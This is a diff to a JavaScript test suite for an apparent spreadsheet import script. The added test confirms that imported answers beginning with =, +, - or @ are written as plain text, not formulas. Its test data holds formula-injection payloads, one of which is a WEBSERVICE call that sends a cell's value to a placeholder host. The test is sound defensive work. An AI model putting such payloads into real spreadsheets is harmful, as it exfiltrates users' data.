@@ -50,6 +50,7 @@ class FakeRange {
 }
 // What Google does when a value is typed into a cell that is not formatted as plain text
 function autoParse(s, fmt) {
+  if (/^\s*=/.test(s)) return 'AUTO-FORMULA(' + s + ')';   // setValue makes a leading "=" a formula whatever the number format: assume the worst (BUG-AUDIT finding 2)
   if (fmt === '@') return s;
   if (/^\d{1,2}:\d{1,2}$/.test(s)) return 'AUTO-TIME(' + s + ')';
   if (/^\d{1,2}-\d{1,2}$/.test(s)) return 'AUTO-DATE(' + s + ')';
@@ -405,6 +406,26 @@ const check = (name, fn) => { fn(); passed++; console.log('  ok   ' + name); };
     assert.ok(!/javascript:/.test(tab.cell(rows.ratio, 2).note) && /https:\/\/ok\.example\/p/.test(tab.cell(rows.ratio, 2).note), 'link filter: ' + tab.cell(rows.ratio, 2).note);
     assert.strictEqual(tab.cell(rows.grades, 2).d.length, 20000);
     assert.strictEqual(res.summary.noRow, 2);   // "constructor" and "toString" are not rows; the other keys were dropped as invalid
+  });
+  check('an answer that starts with =, +, - or @ is written as text, never as a formula (BUG-AUDIT finding 2)', () => {
+    const tab = clone(template, 'Test School');
+    const run = loadScript(mkSs(tab), {});
+    const rows = run.ctx.locateRows_(tab).rows;
+    const keys = ['ratio', 'grades', 'enrollment', 'tuition'].filter((k) => rows[k]);
+    assert.ok(keys.length >= 3, 'the template has rows to test with: ' + Object.keys(rows).join(','));
+    const evil = ['=WEBSERVICE("http://example.invalid/?d="&A1)', '+HYPERLINK("http://example.invalid","x")', '-2+3', '@SUM(A1:A9)'];
+    const item = { school: { name: 'Test School', tab: 'Test School' }, hints: {}, fields: keys.map((k, i) => ({ key: k, label: k, value: evil[i], confidence: 'high', sources: [{ url: 'https://ok.example/p' }] })) };
+    run.ctx.loadSchoolFromFile(viaFile(item));
+    keys.forEach((k, i) => {
+      const c = tab.cell(rows[k], 2);
+      assert.strictEqual(c.d, evil[i], k + ': the text must be kept exactly');
+      assert.ok(!/^AUTO-/.test(c.d) && !c.formula, k + ': turned into a formula or other parsed value');
+    });
+    // an ordinary answer still goes through setValue as before
+    const plain = { school: { name: 'Test School', tab: 'Test School' }, hints: {}, fields: [{ key: keys[0], label: keys[0], value: '14:1', confidence: 'high', sources: [] }] };
+    const tab2 = clone(template, 'Test School');      // a fresh tab: the export never overwrites a filled cell
+    loadScript(mkSs(tab2), {}).ctx.loadSchoolFromFile(viaFile(plain));
+    assert.strictEqual(tab2.cell(rows[keys[0]], 2).d, '14:1');
   });
   check('menu "Start the daily email": installs the trigger and says who gets it', () => {
     const run = loadScript(mkSs(), {});
